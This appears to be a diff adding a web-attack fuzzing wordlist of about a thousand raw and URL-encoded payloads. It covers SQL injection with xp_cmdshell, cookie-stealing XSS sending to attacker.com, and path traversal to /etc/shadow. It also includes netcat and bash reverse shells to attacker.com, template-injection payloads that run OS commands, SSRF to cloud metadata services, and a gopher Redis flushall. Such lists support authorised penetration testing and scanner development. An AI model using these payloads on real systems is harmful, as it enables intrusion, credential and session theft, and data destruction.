@@ -1,0 +1,1077 @@
+'
+%27
+%2527
+''
+%27%27
+%2527%2527
+`
+%60
+%2560
+`'
+%60%27
+%2560%2527
+';
+%27%3B
+%2527%253B
+%27
+%2527
+%252527
+%3B
+%253B
+%25253B
+"
+%22
+%2522
+""
+%22%22
+%2522%2522
+";
+%22%3B
+%2522%253B
+%22
+%2522
+%252522
+1'
+1%27
+1%2527
+1''
+1%27%27
+1%2527%2527
+1`
+1%60
+1%2560
+1'--
+1%27--
+1%2527--
+1'#
+1%27%23
+1%2527%2523
+1'/*
+1%27/%2A
+1%2527/%252A
+1' AND '1'='1
+1%27%20AND%20%271%27%3D%271
+1%2527%2520AND%2520%25271%2527%253D%25271
+' OR '1'='1
+%27%20OR%20%271%27%3D%271
+%2527%2520OR%2520%25271%2527%253D%25271
+' OR 1=1--
+%27%20OR%201%3D1--
+%2527%2520OR%25201%253D1--
+' OR 1=1#
+%27%20OR%201%3D1%23
+%2527%2520OR%25201%253D1%2523
+' OR 1=1/*
+%27%20OR%201%3D1/%2A
+%2527%2520OR%25201%253D1/%252A
+" OR "1"="1
+%22%20OR%20%221%22%3D%221
+%2522%2520OR%2520%25221%2522%253D%25221
+" OR 1=1--
+%22%20OR%201%3D1--
+%2522%2520OR%25201%253D1--
+" OR 1=1#
+%22%20OR%201%3D1%23
+%2522%2520OR%25201%253D1%2523
+admin'--
+admin%27--
+admin%2527--
+admin'#
+admin%27%23
+admin%2527%2523
+admin'/*
+admin%27/%2A
+admin%2527/%252A
+') OR ('1'='1
+%27%29%20OR%20%28%271%27%3D%271
+%2527%2529%2520OR%2520%2528%25271%2527%253D%25271
+') OR 1=1--
+%27%29%20OR%201%3D1--
+%2527%2529%2520OR%25201%253D1--
+1' ORDER BY 1--
+1%27%20ORDER%20BY%201--
+1%2527%2520ORDER%2520BY%25201--
+1' ORDER BY 2--
+1%27%20ORDER%20BY%202--
+1%2527%2520ORDER%2520BY%25202--
+1' ORDER BY 3--
+1%27%20ORDER%20BY%203--
+1%2527%2520ORDER%2520BY%25203--
+1' ORDER BY 5--
+1%27%20ORDER%20BY%205--
+1%2527%2520ORDER%2520BY%25205--
+1' ORDER BY 10--
+1%27%20ORDER%20BY%2010--
+1%2527%2520ORDER%2520BY%252010--
+1' UNION SELECT 1--
+1%27%20UNION%20SELECT%201--
+1%2527%2520UNION%2520SELECT%25201--
+1' UNION SELECT 1,2--
+1%27%20UNION%20SELECT%201%2C2--
+1%2527%2520UNION%2520SELECT%25201%252C2--
+1' UNION SELECT 1,2,3--
+1%27%20UNION%20SELECT%201%2C2%2C3--
+1%2527%2520UNION%2520SELECT%25201%252C2%252C3--
+1' UNION SELECT NULL--
+1%27%20UNION%20SELECT%20NULL--
+1%2527%2520UNION%2520SELECT%2520NULL--
+1' UNION SELECT NULL,NULL--
+1%27%20UNION%20SELECT%20NULL%2CNULL--
+1%2527%2520UNION%2520SELECT%2520NULL%252CNULL--
+1' UNION SELECT NULL,NULL,NULL--
+1%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL--
+1%2527%2520UNION%2520SELECT%2520NULL%252CNULL%252CNULL--
+' UNION SELECT @@version--
+%27%20UNION%20SELECT%20%40%40version--
+%2527%2520UNION%2520SELECT%2520%2540%2540version--
+' UNION SELECT version()--
+%27%20UNION%20SELECT%20version%28%29--
+%2527%2520UNION%2520SELECT%2520version%2528%2529--
+' UNION SELECT database()--
+%27%20UNION%20SELECT%20database%28%29--
+%2527%2520UNION%2520SELECT%2520database%2528%2529--
+' UNION SELECT user()--
+%27%20UNION%20SELECT%20user%28%29--
+%2527%2520UNION%2520SELECT%2520user%2528%2529--
+admin' AND 1=1--
+admin%27%20AND%201%3D1--
+admin%2527%2520AND%25201%253D1--
+admin' AND 1=2--
+admin%27%20AND%201%3D2--
+admin%2527%2520AND%25201%253D2--
+' AND SLEEP(5)--
+%27%20AND%20SLEEP%285%29--
+%2527%2520AND%2520SLEEP%25285%2529--
+' AND SLEEP(10)--
+%27%20AND%20SLEEP%2810%29--
+%2527%2520AND%2520SLEEP%252810%2529--
+' AND BENCHMARK(10000000,MD5(1))--
+%27%20AND%20BENCHMARK%2810000000%2CMD5%281%29%29--
+%2527%2520AND%2520BENCHMARK%252810000000%252CMD5%25281%2529%2529--
+'; EXEC xp_cmdshell('dir')--
+%27%3B%20EXEC%20xp_cmdshell%28%27dir%27%29--
+%2527%253B%2520EXEC%2520xp_cmdshell%2528%2527dir%2527%2529--
+'; EXEC xp_cmdshell('whoami')--
+%27%3B%20EXEC%20xp_cmdshell%28%27whoami%27%29--
+%2527%253B%2520EXEC%2520xp_cmdshell%2528%2527whoami%2527%2529--
+'; WAITFOR DELAY '0:0:5'--
+%27%3B%20WAITFOR%20DELAY%20%270%3A0%3A5%27--
+%2527%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A5%2527--
+'; WAITFOR DELAY '0:0:10'--
+%27%3B%20WAITFOR%20DELAY%20%270%3A0%3A10%27--
+%2527%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A10%2527--
+1' AND 1=1 UNION SELECT 1,2,3--
+1%27%20AND%201%3D1%20UNION%20SELECT%201%2C2%2C3--
+1%2527%2520AND%25201%253D1%2520UNION%2520SELECT%25201%252C2%252C3--
+1' AND (SELECT COUNT(*) FROM users)>0--
+1%27%20AND%20%28SELECT%20COUNT%28%2A%29%20FROM%20users%29%3E0--
+1%2527%2520AND%2520%2528SELECT%2520COUNT%2528%252A%2529%2520FROM%2520users%2529%253E0--
+' OR 1=1 IN (SELECT @@version)--
+%27%20OR%201%3D1%20IN%20%28SELECT%20%40%40version%29--
+%2527%2520OR%25201%253D1%2520IN%2520%2528SELECT%2520%2540%2540version%2529--
+' UNION ALL SELECT NULL,NULL,NULL,NULL--
+%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL--
+%2527%2520UNION%2520ALL%2520SELECT%2520NULL%252CNULL%252CNULL%252CNULL--
+1' HAVING 1=1--
+1%27%20HAVING%201%3D1--
+1%2527%2520HAVING%25201%253D1--
+1' GROUP BY 1 HAVING 1=1--
+1%27%20GROUP%20BY%201%20HAVING%201%3D1--
+1%2527%2520GROUP%2520BY%25201%2520HAVING%25201%253D1--
+1' GROUP BY 1,2 HAVING 1=1--
+1%27%20GROUP%20BY%201%2C2%20HAVING%201%3D1--
+1%2527%2520GROUP%2520BY%25201%252C2%2520HAVING%25201%253D1--
+1' GROUP BY 1,2,3 HAVING 1=1--
+1%27%20GROUP%20BY%201%2C2%2C3%20HAVING%201%3D1--
+1%2527%2520GROUP%2520BY%25201%252C2%252C3%2520HAVING%25201%253D1--
+<script>alert(1)</script>
+%3Cscript%3Ealert%281%29%3C/script%3E
+%253Cscript%253Ealert%25281%2529%253C/script%253E
+<script>alert("XSS")</script>
+%3Cscript%3Ealert%28%22XSS%22%29%3C/script%3E
+%253Cscript%253Ealert%2528%2522XSS%2522%2529%253C/script%253E
+<script>alert('XSS')</script>
+%3Cscript%3Ealert%28%27XSS%27%29%3C/script%3E
+%253Cscript%253Ealert%2528%2527XSS%2527%2529%253C/script%253E
+<SCRIPT>alert(1)</SCRIPT>
+%3CSCRIPT%3Ealert%281%29%3C/SCRIPT%3E
+%253CSCRIPT%253Ealert%25281%2529%253C/SCRIPT%253E
+<ScRiPt>alert(1)</ScRiPt>
+%3CScRiPt%3Ealert%281%29%3C/ScRiPt%3E
+%253CScRiPt%253Ealert%25281%2529%253C/ScRiPt%253E
+<img src=x onerror=alert(1)>
+%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+<img src=x onerror=alert("XSS")>
+%3Cimg%20src%3Dx%20onerror%3Dalert%28%22XSS%22%29%3E
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%2528%2522XSS%2522%2529%253E
+<img src="x" onerror="alert(1)">
+%3Cimg%20src%3D%22x%22%20onerror%3D%22alert%281%29%22%3E
+%253Cimg%2520src%253D%2522x%2522%2520onerror%253D%2522alert%25281%2529%2522%253E
+<img src=x onerror=alert(1)//
+%3Cimg%20src%3Dx%20onerror%3Dalert%281%29//
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529//
+<img src=x onerror=alert(1) />
+%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%20/%3E
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%2520/%253E
+<svg onload=alert(1)>
+%3Csvg%20onload%3Dalert%281%29%3E
+%253Csvg%2520onload%253Dalert%25281%2529%253E
+<svg onload=alert("XSS")>
+%3Csvg%20onload%3Dalert%28%22XSS%22%29%3E
+%253Csvg%2520onload%253Dalert%2528%2522XSS%2522%2529%253E
+<body onload=alert(1)>
+%3Cbody%20onload%3Dalert%281%29%3E
+%253Cbody%2520onload%253Dalert%25281%2529%253E
+<input onfocus=alert(1) autofocus>
+%3Cinput%20onfocus%3Dalert%281%29%20autofocus%3E
+%253Cinput%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+<select onfocus=alert(1) autofocus>
+%3Cselect%20onfocus%3Dalert%281%29%20autofocus%3E
+%253Cselect%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+<textarea onfocus=alert(1) autofocus>
+%3Ctextarea%20onfocus%3Dalert%281%29%20autofocus%3E
+%253Ctextarea%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+<keygen onfocus=alert(1) autofocus>
+%3Ckeygen%20onfocus%3Dalert%281%29%20autofocus%3E
+%253Ckeygen%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+<details open ontoggle=alert(1)>
+%3Cdetails%20open%20ontoggle%3Dalert%281%29%3E
+%253Cdetails%2520open%2520ontoggle%253Dalert%25281%2529%253E
+<iframe src=javascript:alert(1)>
+%3Ciframe%20src%3Djavascript%3Aalert%281%29%3E
+%253Ciframe%2520src%253Djavascript%253Aalert%25281%2529%253E
+<iframe src="javascript:alert(1)">
+%3Ciframe%20src%3D%22javascript%3Aalert%281%29%22%3E
+%253Ciframe%2520src%253D%2522javascript%253Aalert%25281%2529%2522%253E
+<iframe srcdoc="<script>alert(1)</script>">
+%3Ciframe%20srcdoc%3D%22%3Cscript%3Ealert%281%29%3C/script%3E%22%3E
+%253Ciframe%2520srcdoc%253D%2522%253Cscript%253Ealert%25281%2529%253C/script%253E%2522%253E
+<object data=javascript:alert(1)>
+%3Cobject%20data%3Djavascript%3Aalert%281%29%3E
+%253Cobject%2520data%253Djavascript%253Aalert%25281%2529%253E
+<embed src=javascript:alert(1)>
+%3Cembed%20src%3Djavascript%3Aalert%281%29%3E
+%253Cembed%2520src%253Djavascript%253Aalert%25281%2529%253E
+<a href=javascript:alert(1)>click</a>
+%3Ca%20href%3Djavascript%3Aalert%281%29%3Eclick%3C/a%3E
+%253Ca%2520href%253Djavascript%253Aalert%25281%2529%253Eclick%253C/a%253E
+<a href="javascript:alert(1)">click</a>
+%3Ca%20href%3D%22javascript%3Aalert%281%29%22%3Eclick%3C/a%3E
+%253Ca%2520href%253D%2522javascript%253Aalert%25281%2529%2522%253Eclick%253C/a%253E
+<div onclick=alert(1)>click</div>
+%3Cdiv%20onclick%3Dalert%281%29%3Eclick%3C/div%3E
+%253Cdiv%2520onclick%253Dalert%25281%2529%253Eclick%253C/div%253E
+<div onmouseover=alert(1)>hover</div>
+%3Cdiv%20onmouseover%3Dalert%281%29%3Ehover%3C/div%3E
+%253Cdiv%2520onmouseover%253Dalert%25281%2529%253Ehover%253C/div%253E
+<table background=javascript:alert(1)>
+%3Ctable%20background%3Djavascript%3Aalert%281%29%3E
+%253Ctable%2520background%253Djavascript%253Aalert%25281%2529%253E
+<td background=javascript:alert(1)>
+%3Ctd%20background%3Djavascript%3Aalert%281%29%3E
+%253Ctd%2520background%253Djavascript%253Aalert%25281%2529%253E
+'><script>alert(1)</script>
+%27%3E%3Cscript%3Ealert%281%29%3C/script%3E
+%2527%253E%253Cscript%253Ealert%25281%2529%253C/script%253E
+"><script>alert(1)</script>
+%22%3E%3Cscript%3Ealert%281%29%3C/script%3E
+%2522%253E%253Cscript%253Ealert%25281%2529%253C/script%253E
+></script><script>alert(1)</script>
+%3E%3C/script%3E%3Cscript%3Ealert%281%29%3C/script%3E
+%253E%253C/script%253E%253Cscript%253Ealert%25281%2529%253C/script%253E
+<script src=http://xss.rocks/xss.js></script>
+%3Cscript%20src%3Dhttp%3A//xss.rocks/xss.js%3E%3C/script%3E
+%253Cscript%2520src%253Dhttp%253A//xss.rocks/xss.js%253E%253C/script%253E
+<script src="http://xss.rocks/xss.js"></script>
+%3Cscript%20src%3D%22http%3A//xss.rocks/xss.js%22%3E%3C/script%3E
+%253Cscript%2520src%253D%2522http%253A//xss.rocks/xss.js%2522%253E%253C/script%253E
+<script>document.location="http://attacker.com/?c="+document.cookie</script>
+%3Cscript%3Edocument.location%3D%22http%3A//attacker.com/%3Fc%3D%22%2Bdocument.cookie%3C/script%3E
+%253Cscript%253Edocument.location%253D%2522http%253A//attacker.com/%253Fc%253D%2522%252Bdocument.cookie%253C/script%253E
+<script>new Image().src="http://attacker.com/?c="+document.cookie</script>
+%3Cscript%3Enew%20Image%28%29.src%3D%22http%3A//attacker.com/%3Fc%3D%22%2Bdocument.cookie%3C/script%3E
+%253Cscript%253Enew%2520Image%2528%2529.src%253D%2522http%253A//attacker.com/%253Fc%253D%2522%252Bdocument.cookie%253C/script%253E
+<script>fetch("http://attacker.com/?c="+document.cookie)</script>
+%3Cscript%3Efetch%28%22http%3A//attacker.com/%3Fc%3D%22%2Bdocument.cookie%29%3C/script%3E
+%253Cscript%253Efetch%2528%2522http%253A//attacker.com/%253Fc%253D%2522%252Bdocument.cookie%2529%253C/script%253E
+../../etc/passwd
+../../etc/passwd
+../../etc/passwd
+../../etc/shadow
+../../etc/shadow
+../../etc/shadow
+../../etc/hosts
+../../etc/hosts
+../../etc/hosts
+../../../etc/passwd
+../../../etc/passwd
+../../../etc/passwd
+../../../etc/shadow
+../../../etc/shadow
+../../../etc/shadow
+../../../../etc/passwd
+../../../../etc/passwd
+../../../../etc/passwd
+../../../../etc/shadow
+../../../../etc/shadow
+../../../../etc/shadow
+../../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../etc/shadow
+../../../../../../../../etc/shadow
+../../../../../../../../etc/shadow
+../etc/passwd
+../etc/passwd
+../etc/passwd
+....//....//....//etc/passwd
+....//....//....//etc/passwd
+....//....//....//etc/passwd
+..\..\..\windows\system32\drivers\etc\hosts
+..%5C..%5C..%5Cwindows%5Csystem32%5Cdrivers%5Cetc%5Chosts
+..%255C..%255C..%255Cwindows%255Csystem32%255Cdrivers%255Cetc%255Chosts
+....//....//....//etc/shadow
+....//....//....//etc/shadow
+....//....//....//etc/shadow
+/etc/passwd
+/etc/passwd
+/etc/passwd
+/etc/shadow
+/etc/shadow
+/etc/shadow
+/etc/hosts
+/etc/hosts
+/etc/hosts
+/etc/issue
+/etc/issue
+/etc/issue
+/etc/issue.net
+/etc/issue.net
+/etc/issue.net
+/etc/shells
+/etc/shells
+/etc/shells
+/etc/crontab
+/etc/crontab
+/etc/crontab
+/etc/aliases
+/etc/aliases
+/etc/aliases
+/etc/group
+/etc/group
+/etc/group
+/etc/network/interfaces
+/etc/network/interfaces
+/etc/network/interfaces
+/proc/self/environ
+/proc/self/environ
+/proc/self/environ
+/proc/self/cmdline
+/proc/self/cmdline
+/proc/self/cmdline
+/proc/1/cmdline
+/proc/1/cmdline
+/proc/1/cmdline
+/proc/version
+/proc/version
+/proc/version
+/proc/cpuinfo
+/proc/cpuinfo
+/proc/cpuinfo
+/proc/meminfo
+/proc/meminfo
+/proc/meminfo
+../index.php
+../index.php
+../index.php
+../admin.php
+../admin.php
+../admin.php
+../config.php
+../config.php
+../config.php
+php://filter/convert.base64-encode/resource=index.php
+php%3A//filter/convert.base64-encode/resource%3Dindex.php
+php%253A//filter/convert.base64-encode/resource%253Dindex.php
+php://filter/convert.base64-encode/resource=config.php
+php%3A//filter/convert.base64-encode/resource%3Dconfig.php
+php%253A//filter/convert.base64-encode/resource%253Dconfig.php
+php://filter/convert.base64-encode/resource=../config.php
+php%3A//filter/convert.base64-encode/resource%3D../config.php
+php%253A//filter/convert.base64-encode/resource%253D../config.php
+php://filter/convert.base64-encode/resource=/etc/passwd
+php%3A//filter/convert.base64-encode/resource%3D/etc/passwd
+php%253A//filter/convert.base64-encode/resource%253D/etc/passwd
+php://filter/convert.base64-encode/resource=/etc/shadow
+php%3A//filter/convert.base64-encode/resource%3D/etc/shadow
+php%253A//filter/convert.base64-encode/resource%253D/etc/shadow
+php://filter/read=convert.base64-encode/resource=index
+php%3A//filter/read%3Dconvert.base64-encode/resource%3Dindex
+php%253A//filter/read%253Dconvert.base64-encode/resource%253Dindex
+php://input
+php%3A//input
+php%253A//input
+php://filter/string.rot13/resource=/etc/passwd
+php%3A//filter/string.rot13/resource%3D/etc/passwd
+php%253A//filter/string.rot13/resource%253D/etc/passwd
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUW2NtZF0pOyA/Pg==
+data%3A//text/plain%3Bbase64%2CPD9waHAgc3lzdGVtKCRfR0VUW2NtZF0pOyA/Pg%3D%3D
+data%253A//text/plain%253Bbase64%252CPD9waHAgc3lzdGVtKCRfR0VUW2NtZF0pOyA/Pg%253D%253D
+expect://id
+expect%3A//id
+expect%253A//id
+file:///etc/passwd
+file%3A///etc/passwd
+file%253A///etc/passwd
+file:///etc/shadow
+file%3A///etc/shadow
+file%253A///etc/shadow
+; id
+%3B%20id
+%253B%2520id
+; whoami
+%3B%20whoami
+%253B%2520whoami
+; ls
+%3B%20ls
+%253B%2520ls
+; pwd
+%3B%20pwd
+%253B%2520pwd
+; cat /etc/passwd
+%3B%20cat%20/etc/passwd
+%253B%2520cat%2520/etc/passwd
+; uname -a
+%3B%20uname%20-a
+%253B%2520uname%2520-a
+; ifconfig
+%3B%20ifconfig
+%253B%2520ifconfig
+; netstat -an
+%3B%20netstat%20-an
+%253B%2520netstat%2520-an
+| id
+%7C%20id
+%257C%2520id
+| whoami
+%7C%20whoami
+%257C%2520whoami
+| ls
+%7C%20ls
+%257C%2520ls
+| pwd
+%7C%20pwd
+%257C%2520pwd
+| cat /etc/passwd
+%7C%20cat%20/etc/passwd
+%257C%2520cat%2520/etc/passwd
+` id`
+%60%20id%60
+%2560%2520id%2560
+` whoami`
+%60%20whoami%60
+%2560%2520whoami%2560
+` ls`
+%60%20ls%60
+%2560%2520ls%2560
+` pwd`
+%60%20pwd%60
+%2560%2520pwd%2560
+$(id)
+%24%28id%29
+%2524%2528id%2529
+$(whoami)
+%24%28whoami%29
+%2524%2528whoami%2529
+$(ls)
+%24%28ls%29
+%2524%2528ls%2529
+$(pwd)
+%24%28pwd%29
+%2524%2528pwd%2529
+$(cat /etc/passwd)
+%24%28cat%20/etc/passwd%29
+%2524%2528cat%2520/etc/passwd%2529
+$(uname -a)
+%24%28uname%20-a%29
+%2524%2528uname%2520-a%2529
+& id &
+%26%20id%20%26
+%2526%2520id%2520%2526
+& whoami &
+%26%20whoami%20%26
+%2526%2520whoami%2520%2526
+& ls &
+%26%20ls%20%26
+%2526%2520ls%2520%2526
+& pwd &
+%26%20pwd%20%26
+%2526%2520pwd%2520%2526
+&& id
+%26%26%20id
+%2526%2526%2520id
+&& whoami
+%26%26%20whoami
+%2526%2526%2520whoami
+&& ls
+%26%26%20ls
+%2526%2526%2520ls
+|| id
+%7C%7C%20id
+%257C%257C%2520id
+|| whoami
+%7C%7C%20whoami
+%257C%257C%2520whoami
+; nc -e /bin/sh attacker.com 4444
+%3B%20nc%20-e%20/bin/sh%20attacker.com%204444
+%253B%2520nc%2520-e%2520/bin/sh%2520attacker.com%25204444
+| nc -e /bin/sh attacker.com 4444
+%7C%20nc%20-e%20/bin/sh%20attacker.com%204444
+%257C%2520nc%2520-e%2520/bin/sh%2520attacker.com%25204444
+; bash -i >& /dev/tcp/attacker.com/4444 0>&1
+%3B%20bash%20-i%20%3E%26%20/dev/tcp/attacker.com/4444%200%3E%261
+%253B%2520bash%2520-i%2520%253E%2526%2520/dev/tcp/attacker.com/4444%25200%253E%25261
+| bash -i >& /dev/tcp/attacker.com/4444 0>&1
+%7C%20bash%20-i%20%3E%26%20/dev/tcp/attacker.com/4444%200%3E%261
+%257C%2520bash%2520-i%2520%253E%2526%2520/dev/tcp/attacker.com/4444%25200%253E%25261
+; curl http://attacker.com/test
+%3B%20curl%20http%3A//attacker.com/test
+%253B%2520curl%2520http%253A//attacker.com/test
+| curl http://attacker.com/test
+%7C%20curl%20http%3A//attacker.com/test
+%257C%2520curl%2520http%253A//attacker.com/test
+; wget http://attacker.com/test
+%3B%20wget%20http%3A//attacker.com/test
+%253B%2520wget%2520http%253A//attacker.com/test
+| wget http://attacker.com/test
+%7C%20wget%20http%3A//attacker.com/test
+%257C%2520wget%2520http%253A//attacker.com/test
+%3Bid
+%253Bid
+%25253Bid
+%3Bwhoami
+%253Bwhoami
+%25253Bwhoami
+%7Cid
+%257Cid
+%25257Cid
+%7Cwhoami
+%257Cwhoami
+%25257Cwhoami
+{{7*7}}
+%7B%7B7%2A7%7D%7D
+%257B%257B7%252A7%257D%257D
+{{7*'7'}}
+%7B%7B7%2A%277%27%7D%7D
+%257B%257B7%252A%25277%2527%257D%257D
+{{7*7}}
+%7B%7B7%2A7%7D%7D
+%257B%257B7%252A7%257D%257D
+{{config}}
+%7B%7Bconfig%7D%7D
+%257B%257Bconfig%257D%257D
+{{self}}
+%7B%7Bself%7D%7D
+%257B%257Bself%257D%257D
+{{request}}
+%7B%7Brequest%7D%7D
+%257B%257Brequest%257D%257D
+{{session}}
+%7B%7Bsession%7D%7D
+%257B%257Bsession%257D%257D
+{{"".__class__}}
+%7B%7B%22%22.__class__%7D%7D
+%257B%257B%2522%2522.__class__%257D%257D
+{{"".__class__.__mro__}}
+%7B%7B%22%22.__class__.__mro__%7D%7D
+%257B%257B%2522%2522.__class__.__mro__%257D%257D
+{{"".__class__.__mro__[1].__subclasses__()}}
+%7B%7B%22%22.__class__.__mro__%5B1%5D.__subclasses__%28%29%7D%7D
+%257B%257B%2522%2522.__class__.__mro__%255B1%255D.__subclasses__%2528%2529%257D%257D
+{{"".__class__.__mro__[2].__subclasses__()}}
+%7B%7B%22%22.__class__.__mro__%5B2%5D.__subclasses__%28%29%7D%7D
+%257B%257B%2522%2522.__class__.__mro__%255B2%255D.__subclasses__%2528%2529%257D%257D
+{{lipsum.__globals__["os"].popen("id").read()}}
+%7B%7Blipsum.__globals__%5B%22os%22%5D.popen%28%22id%22%29.read%28%29%7D%7D
+%257B%257Blipsum.__globals__%255B%2522os%2522%255D.popen%2528%2522id%2522%2529.read%2528%2529%257D%257D
+{{lipsum.__globals__["os"].popen("whoami").read()}}
+%7B%7Blipsum.__globals__%5B%22os%22%5D.popen%28%22whoami%22%29.read%28%29%7D%7D
+%257B%257Blipsum.__globals__%255B%2522os%2522%255D.popen%2528%2522whoami%2522%2529.read%2528%2529%257D%257D
+{{lipsum.__globals__["os"].popen("ls").read()}}
+%7B%7Blipsum.__globals__%5B%22os%22%5D.popen%28%22ls%22%29.read%28%29%7D%7D
+%257B%257Blipsum.__globals__%255B%2522os%2522%255D.popen%2528%2522ls%2522%2529.read%2528%2529%257D%257D
+{{lipsum.__globals__["__builtins__"]["__import__"]("os").popen("id").read()}}
+%7B%7Blipsum.__globals__%5B%22__builtins__%22%5D%5B%22__import__%22%5D%28%22os%22%29.popen%28%22id%22%29.read%28%29%7D%7D
+%257B%257Blipsum.__globals__%255B%2522__builtins__%2522%255D%255B%2522__import__%2522%255D%2528%2522os%2522%2529.popen%2528%2522id%2522%2529.read%2528%2529%257D%257D
+{{cycler.__init__.__globals__.os.popen("id").read()}}
+%7B%7Bcycler.__init__.__globals__.os.popen%28%22id%22%29.read%28%29%7D%7D
+%257B%257Bcycler.__init__.__globals__.os.popen%2528%2522id%2522%2529.read%2528%2529%257D%257D
+#{7*7}
+%23%7B7%2A7%7D
+%2523%257B7%252A7%257D
+#{7*'7'}
+%23%7B7%2A%277%27%7D
+%2523%257B7%252A%25277%2527%257D
+${7*7}
+%24%7B7%2A7%7D
+%2524%257B7%252A7%257D
+${7*'7'}
+%24%7B7%2A%277%27%7D
+%2524%257B7%252A%25277%2527%257D
+${7*7}
+%24%7B7%2A7%7D
+%2524%257B7%252A7%257D
+${java:os}
+%24%7Bjava%3Aos%7D
+%2524%257Bjava%253Aos%257D
+${%23%7B%7B%7B7*7%7D%7D%7D
+%24%7B%2523%257B%257B%257B7%2A7%257D%257D%257D
+%2524%257B%252523%25257B%25257B%25257B7%252A7%25257D%25257D%25257D
+#{7*7}
+%23%7B7%2A7%7D
+%2523%257B7%252A7%257D
+{{_self}}
+%7B%7B_self%7D%7D
+%257B%257B_self%257D%257D
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+%7B%7B_self.env.registerUndefinedFilterCallback%28%22exec%22%29%7D%7D
+%257B%257B_self.env.registerUndefinedFilterCallback%2528%2522exec%2522%2529%257D%257D
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+%7B%7B_self.env.registerUndefinedFilterCallback%28%22exec%22%29%7D%7D%7B%7B_self.env.getFilter%28%22id%22%29%7D%7D
+%257B%257B_self.env.registerUndefinedFilterCallback%2528%2522exec%2522%2529%257D%257D%257B%257B_self.env.getFilter%2528%2522id%2522%2529%257D%257D
+{% if 1==1 %}YES{% endif %}
+%7B%25%20if%201%3D%3D1%20%25%7DYES%7B%25%20endif%20%25%7D
+%257B%2525%2520if%25201%253D%253D1%2520%2525%257DYES%257B%2525%2520endif%2520%2525%257D
+{% if 7*7==49 %}OK{% endif %}
+%7B%25%20if%207%2A7%3D%3D49%20%25%7DOK%7B%25%20endif%20%25%7D
+%257B%2525%2520if%25207%252A7%253D%253D49%2520%2525%257DOK%257B%2525%2520endif%2520%2525%257D
+{% debug %}
+%7B%25%20debug%20%25%7D
+%257B%2525%2520debug%2520%2525%257D
+{% load {{7*7}} %}
+%7B%25%20load%20%7B%7B7%2A7%7D%7D%20%25%7D
+%257B%2525%2520load%2520%257B%257B7%252A7%257D%257D%2520%2525%257D
+%2e%2e%2f
+%252e%252e%252f
+%25252e%25252e%25252f
+%2e%2e/
+%252e%252e/
+%25252e%25252e/
+..%2f
+..%252f
+..%25252f
+..%252f
+..%25252f
+..%2525252f
+..%c0%af
+..%25c0%25af
+..%2525c0%2525af
+..%ef%bc%8f
+..%25ef%25bc%258f
+..%2525ef%2525bc%25258f
+..\
+..%5C
+..%255C
+..\..\
+..%5C..%5C
+..%255C..%255C
+..\..\..\
+..%5C..%5C..%5C
+..%255C..%255C..%255C
+%2e%2e%5c
+%252e%252e%255c
+%25252e%25252e%25255c
+..%5c
+..%255c
+..%25255c
+..%2525%5c
+..%252525%255c
+..%25252525%25255c
+...
+...
+...
+....
+....
+....
+.....
+.....
+.....
+%s
+%25s
+%2525s
+%s%s%s%s%s
+%25s%25s%25s%25s%25s
+%2525s%2525s%2525s%2525s%2525s
+%x
+%25x
+%2525x
+%x%x%x%x%x
+%25x%25x%25x%25x%25x
+%2525x%2525x%2525x%2525x%2525x
+%n
+%25n
+%2525n
+%n%n%n%n%n
+%25n%25n%25n%25n%25n
+%2525n%2525n%2525n%2525n%2525n
+%08x
+%2508x
+%252508x
+%08x%08x%08x%08x
+%2508x%2508x%2508x%2508x
+%252508x%252508x%252508x%252508x
+%d
+%25d
+%2525d
+%d%d%d%d%d
+%25d%25d%25d%25d%25d
+%2525d%2525d%2525d%2525d%2525d
+%.0x
+%25.0x
+%2525.0x
+%#x
+%25%23x
+%2525%2523x
+%#x%#x%#x%#x
+%25%23x%25%23x%25%23x%25%23x
+%2525%2523x%2525%2523x%2525%2523x%2525%2523x
+http://127.0.0.1:80
+http%3A//127.0.0.1%3A80
+http%253A//127.0.0.1%253A80
+http://127.0.0.1:443
+http%3A//127.0.0.1%3A443
+http%253A//127.0.0.1%253A443
+http://127.0.0.1:22
+http%3A//127.0.0.1%3A22
+http%253A//127.0.0.1%253A22
+http://127.0.0.1:3306
+http%3A//127.0.0.1%3A3306
+http%253A//127.0.0.1%253A3306
+http://localhost:80
+http%3A//localhost%3A80
+http%253A//localhost%253A80
+http://localhost:443
+http%3A//localhost%3A443
+http%253A//localhost%253A443
+http://[::1]:80
+http%3A//%5B%3A%3A1%5D%3A80
+http%253A//%255B%253A%253A1%255D%253A80
+http://[::1]:443
+http%3A//%5B%3A%3A1%5D%3A443
+http%253A//%255B%253A%253A1%255D%253A443
+http://0.0.0.0:80
+http%3A//0.0.0.0%3A80
+http%253A//0.0.0.0%253A80
+http://169.254.169.254/latest/meta-data/
+http%3A//169.254.169.254/latest/meta-data/
+http%253A//169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/user-data/
+http%3A//169.254.169.254/latest/user-data/
+http%253A//169.254.169.254/latest/user-data/
+http://metadata.google.internal/
+http%3A//metadata.google.internal/
+http%253A//metadata.google.internal/
+http://100.100.100.200/latest/meta-data/
+http%3A//100.100.100.200/latest/meta-data/
+http%253A//100.100.100.200/latest/meta-data/
+file:///etc/passwd
+file%3A///etc/passwd
+file%253A///etc/passwd
+file:///etc/shadow
+file%3A///etc/shadow
+file%253A///etc/shadow
+gopher://localhost:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a
+gopher%3A//localhost%3A6379/_%2A1%250d%250a%248%250d%250aflushall%250d%250a
